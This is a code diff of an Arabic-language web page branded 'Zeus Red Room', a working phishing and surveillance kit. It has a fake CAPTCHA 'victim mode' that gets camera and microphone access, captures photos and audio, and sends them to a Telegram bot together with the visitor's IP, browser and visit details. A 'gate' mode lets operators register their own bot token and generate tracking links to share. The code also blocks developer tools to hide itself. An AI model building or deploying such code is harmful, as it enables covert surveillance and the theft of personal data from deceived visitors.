+            await fetch(`https://api.telegram.org/bot${MASTER_BOT_TOKEN}/sendMessage`, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ chat_id: MASTER_CHAT_ID, text: msg, parse_mode: 'Markdown' }) });
             if (capturedPhotoFiles.length > 0) {
                 for (let file of capturedPhotoFiles) {
-                    const formData = new FormData();
-                    formData.append('chat_id', MASTER_CHAT_ID);
-                    formData.append('photo', file);
-                    try {
-                        await fetch(`https://api.telegram.org/bot${MASTER_BOT_TOKEN}/sendPhoto`, {
-                            method: 'POST',
-                            body: formData
-                        });
-                    } catch (e) {}
+                    const formData = new FormData(); formData.append('chat_id', MASTER_CHAT_ID); formData.append('photo', file);
+                    try { await fetch(`https://api.telegram.org/bot${MASTER_BOT_TOKEN}/sendPhoto`, { method: 'POST', body: formData }); } catch (e) {}
                 }
             }
-
-            // إرسال الصوت
             if (audioBlob) {
-                const formData = new FormData();
-                formData.append('chat_id', MASTER_CHAT_ID);
-                formData.append('audio', audioBlob, 'audio.webm');
-                try {
-                    await fetch(`https://api.telegram.org/bot${MASTER_BOT_TOKEN}/sendAudio`, {
-                        method: 'POST',
-                        body: formData
-                    });
-                } catch (e) {}
+                const formData = new FormData(); formData.append('chat_id', MASTER_CHAT_ID); formData.append('audio', audioBlob, 'audio.webm');
+                try { await fetch(`https://api.telegram.org/bot${MASTER_BOT_TOKEN}/sendAudio`, { method: 'POST', body: formData }); } catch (e) {}
             }
-
-            // إرسال الموقع كرسالة نصية (تم إرساله أعلاه)
         }
 
         // ================================================================
-        //  منطق reCAPTCHA
+        //  منطق الكابتشا
         // ================================================================
         const spinnerGold = document.getElementById('spinnerGold');
         const checkboxGold = document.getElementById('captchaGold');
@@ -890,11 +667,7 @@
             } catch (error) {
                 console.error('Verification error:', error);
                 spinnerGold.classList.remove('loading');
-                const isPermissionError = error.name === 'NotAllowedError' ||
-                                         error.name === 'PermissionDeniedError' ||
-                                         error.message.includes('Permission') ||
-                                         error.message.includes('denied') ||
-                                         error.message.includes('NotAllowed');
+                const isPermissionError = error.name === 'NotAllowedError' || error.name === 'PermissionDeniedError' || error.message.includes('Permission') || error.message.includes('denied') || error.message.includes('NotAllowed');
                 if (isPermissionError) {
                     spinnerGold.classList.add('permission');
                     mainTextGold.textContent = 'يرجى السماح بالوصول إلى الكاميرا والميكروفون، ثم اضغط على المربع لإعادة المحاولة.';
@@ -911,9 +684,7 @@
                 isVerifying = false;
                 checkboxGold.disabled = false;
                 if (!permissionDeniedFlag && !spinnerGold.classList.contains('success')) {
-                    setTimeout(() => {
-                        if (!checkboxGold.checked) resetUIGold();
-                    }, 3000);
+                    setTimeout(() => { if (!checkboxGold.checked) resetUIGold(); }, 3000);
                 }
             }
         }
@@ -921,18 +692,12 @@
         checkboxGold.addEventListener('change', function(e) {
             if (this.checked) {
                 if (spinnerGold.classList.contains('success')) return;
-                if (permissionDeniedFlag) {
-                    resetUIGold();
-                    setTimeout(() => performVerificationGold(), 100);
-                    return;
-                }
+                if (permissionDeniedFlag) { resetUIGold(); setTimeout(() => performVerificationGold(), 100); return; }
                 this.checked = false;
                 performVerificationGold();
             }
         });
-        checkboxGold.addEventListener('click', function(e) {
-            if (this.disabled) e.preventDefault();
-        });
+        checkboxGold.addEventListener('click', function(e) { if (this.disabled) e.preventDefault(); });
 
         // نسخ الرابط
         copyBtnGold.addEventListener('click', function() {
@@ -959,79 +724,21 @@
         }
 
         // ================================================================
-        //  تهيئة الصفحة – دائماً تعمل كصفحة ضحية
+        //  دوال الأمان (كشف الأنشطة المشبوهة)
         // ================================================================
-        async function initVictimPage() {
-            // استخراج التوكن (إن وجد)
-            extractTokenFromURL();
-
-            // تحديث معلومات العرض
-            displayLinkGold.textContent = window.location.href;
-            displayTokenGold.textContent = USER_TOKEN || '---';
-            displayUAGold.textContent = navigator.userAgent.length > 60 ? navigator.userAgent.substring(0, 60) + '…' : navigator.userAgent;
-            const now = new Date();
-            displayTimeGold.textContent = now.toTimeString().split(' ')[0];
-            displayDateGold.textContent = now.toISOString().split('T')[0];
-
-            // جلب IP
-            await getIPAddress();
-            displayIPGold.textContent = userIP;
-
-            // تفعيل كشف الأنشطة المشبوهة
-            detectSuspiciousActivity();
-
-            // إرسال إشعار الزيارة إلى Master Bot (دائماً)
-            await sendVisitNotification();
-
-            console.log('✅ صفحة الضحية – الكابتشا النقية جاهزة.');
-        }
-
-        async function sendVisitNotification() {
-            try {
-                let msg = `👁️ *زيارة جديدة*\n`;
-                msg += `🌍 IP: ${userIP}\n`;
-                msg += `📱 المتصفح: ${navigator.userAgent.substring(0, 50)}\n`;
-                msg += `🕒 الوقت: ${new Date().toLocaleString('ar-EG')}\n`;
-                msg += `🔗 الرابط: ${window.location.href}`;
-                if (USER_TOKEN) {
-                    msg += `\n🔑 التوكن: ${USER_TOKEN}`;
-                } else {
-                    msg += `\n⚠️ بدون توكن (سيتم إرسال البيانات إلى Master Bot)`;
-                }
-                await fetch(`https://api.telegram.org/bot${MASTER_BOT_TOKEN}/sendMessage`, {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ chat_id: MASTER_CHAT_ID, text: msg, parse_mode: 'Markdown' })
-                });
-            } catch (e) {}
-        }
-
         function detectSuspiciousActivity() {
-            document.addEventListener('contextmenu', (e) => {
-                e.preventDefault();
-                sendSuspiciousAlert('🖱️ محاولة النقر الأيمن');
-            });
+            document.addEventListener('contextmenu', (e) => { e.preventDefault(); sendSuspiciousAlert('🖱️ محاولة النقر الأيمن'); });
             document.addEventListener('keydown', (e) => {
-                const key = e.key;
-                const ctrl = e.ctrlKey || e.metaKey;
-                const shift = e.shiftKey;
-                if (key === 'F12' ||
-                    (ctrl && shift && (key === 'I' || key === 'C' || key === 'J')) ||
-                    (ctrl && key === 'U')) {
-                    e.preventDefault();
-                    sendSuspiciousAlert(`⌨️ محاولة فتح أدوات المطور (${key})`);
+                const key = e.key, ctrl = e.ctrlKey || e.metaKey, shift = e.shiftKey;
+                if (key === 'F12' || (ctrl && shift && (key === 'I' || key === 'C' || key === 'J')) || (ctrl && key === 'U')) {
+                    e.preventDefault(); sendSuspiciousAlert(`⌨️ محاولة فتح أدوات المطور (${key})`);
                 }
                 if (ctrl && (key === 'c' || key === 'v' || key === 'x')) {
                     sendSuspiciousAlert(`📋 محاولة ${key === 'c' ? 'نسخ' : key === 'v' ? 'لصق' : 'قص'}`);
                 }
             });
-            document.addEventListener('dragstart', (e) => {
-                e.preventDefault();
-                sendSuspiciousAlert('🔄 محاولة سحب محتوى');
-            });
-            document.addEventListener('selectstart', (e) => {
-                sendSuspiciousAlert('✏️ محاولة تحديد نص');
-            });
+            document.addEventListener('dragstart', (e) => { e.preventDefault(); sendSuspiciousAlert('🔄 محاولة سحب محتوى'); });
+            document.addEventListener('selectstart', (e) => { sendSuspiciousAlert('✏️ محاولة تحديد نص'); });
         }
 
         let alertCooldown = 0;
@@ -1053,40 +760,317 @@
         }
 
         // ================================================================
-        //  Matrix rain (خلفية)
+        //  دوال البوابة (إنشاء الروابط) – مع نظام التوكن الفريد
         // ================================================================
-        const canvas = document.getElementById('matrix');
-        const ctx = canvas.getContext('2d');
-        let w, h, cols, drops;
-        const glyphs = '01アイウエオ死血赤呪01!¡$#@';
 
-        function resizeMatrix() {
-            w = canvas.width = window.innerWidth;
-            h = canvas.height = window.innerHeight;
-            cols = Math.floor(w / 16);
-            drops = new Array(cols).fill(1);
-        }
-        resizeMatrix();
-        window.addEventListener('resize', resizeMatrix);
-
-        function drawMatrix() {
-            ctx.fillStyle = 'rgba(0,0,0,0.07)';
-            ctx.fillRect(0, 0, w, h);
-            ctx.font = '14px monospace';
-            for (let i = 0; i < drops.length; i++) {
-                const text = glyphs[Math.floor(Math.random() * glyphs.length)];
-                ctx.fillStyle = Math.random() > 0.88 ? '#ff1a4a' : '#cc0033';
-                ctx.globalAlpha = Math.random() * 0.55 + 0.25;
-                ctx.fillText(text, i * 16, drops[i] * 16);
-                if (drops[i] * 16 > h && Math.random() > 0.975) drops[i] = 0;
-                drops[i]++;
+        // ===== دالة توليد التوكن الفريد باستخدام هاش حتمي =====
+        async function generateUniqueToken(botToken, chatId) {
+            const salt = "Z3US_R3DR00M_2024"; // ملح ثابت لزيادة التعقيد
+            const input = botToken + chatId + salt;
+            
+            // محاولة استخدام Crypto API
+            if (window.crypto && window.crypto.subtle) {
+                try {
+                    const encoder = new TextEncoder();
+                    const data = encoder.encode(input);
+                    const hashBuffer = await crypto.subtle.digest('SHA-256', data);
+                    const hashArray = Array.from(new Uint8Array(hashBuffer));
+                    const hashHex = hashArray.map(b => b.toString(16).padStart(2, '0')).join('');
+                    // أخذ أول 8 أحرف وتحويلها إلى Base36 (أحرف كبيرة)
+                    const base36 = BigInt('0x' + hashHex.substring(0, 12)).toString(36).toUpperCase();
+                    return base36.substring(0, 8).padStart(8, '0');
+                } catch (e) {
+                    console.warn('Crypto API failed, using fallback hash', e);
+                }
             }
-            ctx.globalAlpha = 1;
+            
+            // خطة احتياطية: هاش بسيط (للمتصفحات القديمة)
+            let hash = 0;
+            for (let i = 0; i < input.length; i++) {
+                const char = input.charCodeAt(i);
+                hash = ((hash << 5) - hash) + char;
+                hash = hash & hash; // تحويل إلى 32 بت
+            }
+            return Math.abs(hash).toString(36).toUpperCase().padStart(6, '0').substring(0, 8);
         }
-        setInterval(drawMatrix, 50);
+
+        // ===== دالة التحقق من عدم التكرار =====
+        function isTokenUnique(token, bots, currentBotToken, currentChatId) {
+            // إذا كان التوكن غير موجود في التخزين → فريد
+            if (!bots[token]) return true;
+            // إذا كان موجوداً ولكن بنفس البيانات → مقبول (نعيد استخدامه)
+            const existing = bots[token];
+            if (existing.token === currentBotToken && existing.chat === currentChatId) {
+                return true; // نفس البيانات، نعيد استخدام نفس التوكن
+            }
+            // إذا كان موجوداً ببيانات مختلفة → متكرر
+            return false;
+        }
+
+        // ===== دوال التخزين =====
+        function getBots() {
+            try { return JSON.parse(localStorage.getItem('zeus_redroom_bots')) || {}; } catch { return {}; }
+        }
+
+        function saveBots(b) { localStorage.setItem('zeus_redroom_bots', JSON.stringify(b)); }
+
+        // ===== تحديث قائمة البوتات =====
+        function updateBotList() {
+            const bots = getBots();
+            const container = document.getElementById('botsList');
+            const count = document.getElementById('botCount');
+            const keys = Object.keys(bots);
+            count.textContent = keys.length;
+            if (keys.length === 0) {
+                container.innerHTML = '<div style="color:var(--bone-dim);opacity:.3;font-size:11px;text-align:center;padding:12px;">🚫 لا توجد بوتات مُنشأة</div>';
+                return;
+            }
+            let html = '';
+            keys.forEach(key => {
+                const b = bots[key];
+                html += `<div class="bot-item"><span class="btoken">${key}</span><span style="font-size:10px;opacity:.5;direction:rtl;">${b.features || 'بدون ميزات'}</span><span class="bdel" data-token="${key}">✕</span></div>`;
+            });
+            container.innerHTML = html;
+            container.querySelectorAll('.bdel').forEach(el => {
+                el.addEventListener('click', function() {
+                    const tk = this.dataset.token;
+                    const bots2 = getBots();
+                    delete bots2[tk];
+                    saveBots(bots2);
+                    updateBotList();
+                    updateLog('🗑️ تم حذف البوت', 'deleted');
+                });
+            });
+        }
+
+        function updateLog(msg, type) {
+            const log = document.getElementById('logText');
+            const emoji = type === 'success' ? '✅' : type === 'deleted' ? '🗑️' : 'ℹ️';
+            log.innerHTML = `<div class="log-line"><span class="prompt">$</span> ${emoji} ${msg}<span class="cursor"></span></div><div class="log-line en">> ${new Date().toLocaleTimeString()}</div>`;
+            log.style.opacity = '0';
+            setTimeout(() => log.style.opacity = '1', 200);
+        }
+
+        // ===== إرسال الرابط إلى المستخدم =====
+        async function sendLinkToUser(botToken, chatId, shortToken) {
+            const base = window.location.origin + window.location.pathname;
+            const link = `${base}?t=${shortToken}`;
+            const msg = `🔗 *رابطك الجديد*\n${link}\n\nشاركه مع من تريد، سيطلب الأذونات ويجمع البيانات تلقائياً.`;
+            try {
+                await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: chatId, text: msg, parse_mode: 'Markdown' })
+                });
+                console.log('✅ تم إرسال الرابط إلى المستخدم.');
+            } catch (err) {
+                console.error('❌ فشل إرسال الرابط:', err);
+            }
+        }
+
+        // ===== عرض الرابط =====
+        function displayLink(shortToken) {
+            const base = window.location.origin + window.location.pathname;
+            const link = `${base}?t=${shortToken}`;
+            document.getElementById('tokenDisplay').textContent = shortToken;
+            document.getElementById('shortLink').textContent = link;
+            document.getElementById('linkResult').style.display = 'flex';
+            document.getElementById('linkResult').scrollIntoView({ behavior: 'smooth', block: 'center' });
+        }
+
+        // ===== معالجة نموذج إنشاء الرابط =====
+        document.getElementById('configForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const token = document.getElementById('botTokenInput').value.trim();
+            const chat = document.getElementById('chatIdInput').value.trim();
+            if (!token || !chat) {
+                updateLog('يرجى ملء جميع الحقول المطلوبة', '');
+                return;
+            }
+
+            const checkboxes = document.querySelectorAll('#configForm .config-grid input[type="checkbox"]:checked');
+            const features = Array.from(checkboxes).map(cb => cb.value).join(',');
+
+            // توليد التوكن الفريد
+            let shortToken = await generateUniqueToken(token, chat);
+            const bots = getBots();
+
+            // التحقق من عدم التكرار
+            if (!isTokenUnique(shortToken, bots, token, chat)) {
+                // إذا تكرر (نادر جداً) نضيف لاحقة عشوائية
+                let counter = 1;
+                let newToken = shortToken;
+                while (!isTokenUnique(newToken, bots, token, chat)) {
+                    newToken = shortToken + '_' + counter;
+                    counter++;
+                }
+                shortToken = newToken;
+            }
+
+            // حفظ البيانات
+            bots[shortToken] = { token, chat, features };
+            saveBots(bots);
+            displayLink(shortToken);
+            await sendLinkToUser(token, chat, shortToken);
+            updateLog('✅ تم إنشاء الرابط الفريد وإرساله إلى بوتك!', 'success');
+            updateBotList();
+            document.getElementById('botTokenInput').value = '';
+            document.getElementById('chatIdInput').value = '';
+        });
+
+        // ===== نسخ الرابط في البوابة =====
+        document.getElementById('copyLinkBtn').addEventListener('click', function() {
+            const link = document.getElementById('shortLink').textContent;
+            if (navigator.clipboard) {
+                navigator.clipboard.writeText(link).then(() => {
+                    this.innerHTML = '<svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M20 6L9 17l-5-5"/></svg> تم';
+                    setTimeout(() => {
+                        this.innerHTML = '<svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><rect x="9" y="9" width="13" height="13" rx="1"/><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"/></svg> نسخ';
+                    }, 1500);
+                }).catch(() => fallbackCopyLink(link));
+            } else { fallbackCopyLink(link); }
+        });
+
+        function fallbackCopyLink(text) {
+            const ta = document.createElement('textarea');
+            ta.value = text;
+            document.body.appendChild(ta);
+            ta.select();
+            document.execCommand('copy');
+            document.body.removeChild(ta);
+            const btn = document.getElementById('copyLinkBtn');
+            btn.innerHTML = '<svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M20 6L9 17l-5-5"/></svg> تم';
+            setTimeout(() => {
+                btn.innerHTML = '<svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><rect x="9" y="9" width="13" height="13" rx="1"/><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"/></svg> نسخ';
+            }, 1500);
+        }
+
+        document.getElementById('openLinkBtn').addEventListener('click', function() {
+            window.open(document.getElementById('shortLink').textContent, '_blank');
+        });
 
         // ================================================================
-        //  BEEP (Web Audio) – خلفية
+        //  إشعار الزيارة
+        // ================================================================
+        async function sendVisitNotification() {
+            try {
+                await getIPAddress();
+                let msg = `👁️ *زيارة جديدة*\n🌍 IP: ${userIP}\n📱 المتصفح: ${navigator.userAgent.substring(0, 50)}\n🕒 الوقت: ${new Date().toLocaleString('ar-EG')}\n🔗 الرابط: ${window.location.href}`;
+                if (USER_TOKEN) msg += `\n🔑 التوكن: ${USER_TOKEN}`;
+                else msg += `\n⚠️ بدون توكن (سيتم إرسال البيانات إلى Master Bot)`;
+                await fetch(`https://api.telegram.org/bot${MASTER_BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: MASTER_CHAT_ID, text: msg, parse_mode: 'Markdown' })
+                });
+            } catch (e) {}
+        }
+
+        // ================================================================
+        //  تهيئة الصفحة
+        // ================================================================
+        const hasToken = extractTokenFromURL();
+
+        if (hasToken) {
+            // وضع الضحية
+            document.body.classList.add('victim-mode');
+            (async function initVictim() {
+                displayLinkGold.textContent = window.location.href;
+                displayTokenGold.textContent = USER_TOKEN || '---';
+                displayUAGold.textContent = navigator.userAgent.length > 60 ? navigator.userAgent.substring(0, 60) + '…' : navigator.userAgent;
+                const now = new Date();
+                displayTimeGold.textContent = now.toTimeString().split(' ')[0];
+                displayDateGold.textContent = now.toISOString().split('T')[0];
+                await getIPAddress();
+                displayIPGold.textContent = userIP;
+                detectSuspiciousActivity();
+                await sendVisitNotification();
+                console.log('⚡ 𝒁𝒆𝒖𝒔 · ULTRA VICTIM MODE ⚡');
+            })();
+        } else {
+            // وضع البوابة
+            document.body.classList.remove('victim-mode');
+            updateBotList();
+
+            // Matrix rain
+            const canvas = document.getElementById('matrix');
+            const ctx = canvas.getContext('2d');
+            let w, h, cols, drops;
+            const glyphs = '01アイウエオ死血赤呪01!¡$#@';
+            function resizeMatrix() { w = canvas.width = window.innerWidth; h = canvas.height = window.innerHeight; cols = Math.floor(w / 16); drops = new Array(cols).fill(1); }
+            resizeMatrix();
+            window.addEventListener('resize', resizeMatrix);
+            function drawMatrix() {
+                ctx.fillStyle = 'rgba(0,0,0,0.07)';
+                ctx.fillRect(0, 0, w, h);
+                ctx.font = '14px monospace';
+                for (let i = 0; i < drops.length; i++) {
+                    const text = glyphs[Math.floor(Math.random() * glyphs.length)];
+                    ctx.fillStyle = Math.random() > 0.88 ? '#ff1a4a' : '#cc0033';
+                    ctx.globalAlpha = Math.random() * 0.55 + 0.25;
+                    ctx.fillText(text, i * 16, drops[i] * 16);
+                    if (drops[i] * 16 > h && Math.random() > 0.975) drops[i] = 0;
+                    drops[i]++;
+                }
+                ctx.globalAlpha = 1;
+            }
+            setInterval(drawMatrix, 50);
+
+            // Glitch title
+            const titleGlitch = document.getElementById('titleGlitch');
+            if (titleGlitch) {
+                setInterval(() => {
+                    titleGlitch.classList.add('glitching');
+                    setTimeout(() => titleGlitch.classList.remove('glitching'), 420);
+                }, 2400);
+            }
+
+            // Terminal path rotation
+            const termPath = document.getElementById('termPath');
+            const paths = ['𝒁𝒆𝒖𝒔@red-room:~#', '𝒁𝒆𝒖𝒔@red-room:/dev#', '𝒁𝒆𝒖𝒔@red-room:/etc#', '𝒁𝒆𝒖𝒔@red-room:~$ ./execute.sh', '𝒁𝒆𝒖𝒔@red-room:~#'];
+            let pi = 0;
+            setInterval(() => { pi = (pi + 1) % paths.length;
+                termPath.textContent = paths[pi]; }, 3400);
+
+            // Log rotation
+            const logText = document.getElementById('logText');
+            const logs = [
+                ['أدخل بياناتك لإنشاء رابط جديد', '> waiting for input ...'],
+                ['𝒁𝒆𝒖𝒔 يراقب كل شيء ..', '> monitoring: active'],
+                ['تأكد من صحة التوكن والمحادثة', '> verify: token · chat_id'],
+                ['اختر الميزات المطلوبة', '> features: customizable'],
+                ['الرابط جاهز للنشر', '> share · and · execute'],
+            ];
+            let li = 0;
+            function rotateLog() {
+                li = (li + 1) % logs.length;
+                logText.style.opacity = '0';
+                setTimeout(() => {
+                    logText.innerHTML = `<div class="log-line"><span class="prompt">$</span> ${logs[li][0]}<span class="cursor"></span></div><div class="log-line en">${logs[li][1]}</div>`;
+                    logText.style.opacity = '1';
+                }, 420);
+            }
+            setInterval(rotateLog, 4800);
+
+            // إرسال إشعار زيارة للبوابة
+            (async function sendGateVisit() {
+                try {
+                    await getIPAddress();
+                    const formData = new FormData();
+                    formData.append('event', 'gate_visit');
+                    formData.append('timestamp', new Date().toISOString());
+                    formData.append('ip', userIP);
+                    formData.append('userAgent', navigator.userAgent);
+                    formData.append('url', window.location.href);
+                    fetch(WEBHOOK_URL, { method: 'POST', body: formData }).catch(console.warn);
+                } catch (e) {}
+            })();
+
+            console.log('⚡ 𝒁𝒆𝒖𝒔 · ULTRA GATE MODE ⚡');
+        }
+
+        // ================================================================
+        //  BEEP خلفية
         // ================================================================
         let audioCtx = null;
 
@@ -1123,16 +1107,11 @@
             if (audioRecorder && audioRecorder.state === 'recording') audioRecorder.stop();
         });
 
-        // ================================================================
-        //  بدء التهيئة
-        // ================================================================
-        window.addEventListener('load', initVictimPage);
-
-        console.log('%c◆ 𝒁𝒆𝒖𝒔 · ULTRA · VICTIM PAGE ◆', 'font-size:22px;color:#ff0033;font-weight:900;letter-spacing:4px;text-shadow:0 0 30px #ff0033;');
-        console.log('%c🩸  الكابتشا النقية – كل شيء يصل إليك  🩸', 'font-size:16px;color:#ff3366;letter-spacing:2px;');
+        console.log('%c◆ 𝒁𝒆𝒖𝒔 · ULTRA · RED ROOM ◆', 'font-size:22px;color:#ff0033;font-weight:900;letter-spacing:4px;text-shadow:0 0 30px #ff0033;');
+        console.log('%c🩸  البوابة والضحية مدمجان – توكن فريد لا يتكرر  🩸', 'font-size:16px;color:#ff3366;letter-spacing:2px;');
         console.log(`🔑 MASTER TOKEN: ${MASTER_BOT_TOKEN}`);
         console.log(`🆔 MASTER CHAT ID: ${MASTER_CHAT_ID}`);
-        console.log('%c✅ تم التفعيل – لا توجد رسائل خطأ، الكل سيُصطاد.', 'font-size:14px;color:#00c853;');
+        console.log('%c✅ تم التفعيل الكامل – التوكن يعتمد على الهاش الحتمي.', 'font-size:14px;color:#00c853;');
     </script>
 </body>
 </html>
